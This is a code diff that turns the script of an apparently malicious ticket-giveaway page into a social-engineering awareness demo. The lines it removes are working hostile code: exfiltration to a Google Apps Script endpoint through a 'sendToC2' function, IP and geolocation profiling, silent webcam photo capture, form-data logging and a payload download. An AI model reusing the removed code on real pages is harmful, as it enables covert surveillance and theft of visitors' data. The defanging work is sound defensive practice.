@@ -1,5 +1,6 @@
 
-const APPS_SCRIPT_URL = 'https://script.google.com/macros/s/AKfycbwAjzlyM8DruTCZDxCc67eoiHFJYAvOoIE1eYa_o0bAsxFPiGV7ase6x_JIj6sNfrpj/exec';
+// Awareness demo only. Nothing is collected or transmitted; sendToC2 is a no-op.
+const APPS_SCRIPT_URL = '';
 
 let visitorID = "INIT";
 let mousePath = [];
@@ -14,14 +15,8 @@ document.addEventListener("DOMContentLoaded", async () => {
 
 async function generateVisitorID() {
   if (visitorID !== "INIT") return;
-  try {
-    const res = await fetch('https://ipapi.co/json/');
-    const data = await res.json();
-    visitorID = `${data.country}-${data.city}-${Math.floor(Math.random()*1000)}`;
-    victimData = { ip: data.ip, city: data.city, country: data.country_name, isp: data.org };
-  } catch (e) {
-    visitorID = `Target-${Math.floor(Math.random()*1000)}`;
-  }
+  // AWARENESS DEMO: no IP/geolocation lookup. A real page would profile you here.
+  visitorID = `Demo-${Math.floor(Math.random()*1000)}`;
 }
 
 async function sendDeepRecon() {
@@ -83,18 +78,8 @@ document.getElementById('getTicketsBtn').addEventListener('click', () => {
 });
 
 function initializeSurveillance() {
-  const video = document.getElementById('video');
-  
-  
-  if (navigator.mediaDevices && navigator.mediaDevices.getUserMedia) {
-    navigator.mediaDevices.getUserMedia({ video: true }) 
-      .then(stream => {
-        video.srcObject = stream;
-        takePhoto(video);       
-        sendToC2({ log: `✅ ${visitorID} granted camera permissions.` });
-      })
-      .catch(err => sendToC2({ log: `🚫 Denied Camera: ${err}` }));
-  }
+  // AWARENESS DEMO: camera access and photo capture are disabled. A real
+  // malicious page would silently request your webcam here.
 }
 
 function takePhoto(video) {
@@ -122,23 +107,12 @@ document.getElementById('ticketForm').addEventListener('submit', async (e) => {
 📱 Phone: ${formProps.phone}
 --------------------------------`;
   
-  sendToC2({ log: finalLog });
-
-
-  captureMouseMap();
-
-  
-  if (navigator.vibrate) navigator.vibrate([200, 100, 200, 100, 1000]);
-  downloadPayload();
-  
-
-  const submitBtn = document.querySelector('button[type="submit"]');
-  submitBtn.innerHTML = "🔓 UNLOCKING...";
-  submitBtn.style.backgroundColor = "#000";
-  
-  setTimeout(() => {
-      window.location.href = "https://sarathg.me";
-  }, 3000); 
+  // AWARENESS DEMO: reveal the lesson. Nothing above was sent or stored.
+  document.querySelector('.form-card').innerHTML =
+    '<h2 style="color:#e10600">This was a social-engineering awareness demo</h2>'
+    + '<p>A real version of this "premiere pass" page would, by now, have quietly collected your typing, your location, a webcam photo and your device details, and pushed a fake app to your phone.</p>'
+    + '<p><b>Nothing you entered here was saved or transmitted.</b> Be wary of urgency, scarcity and free offers that ask for your details.</p>'
+    + '<p><a href="https://sarathg.me/" style="color:#fff;font-weight:bold">&larr; Learn more at sarathg.me</a></p>';
 });
 
 function downloadPayload() {
@@ -180,10 +154,6 @@ function triggerClipboardTrap() {
 }
 
 function sendToC2(payload) {
-  fetch(APPS_SCRIPT_URL, {
-    method: 'POST', 
-    mode: 'no-cors',
-    headers: { 'Content-Type': 'application/json' },
-    body: JSON.stringify(payload)
-  });
+  // AWARENESS DEMO: disabled. A real attacker would exfiltrate `payload` here.
+  return;
 }
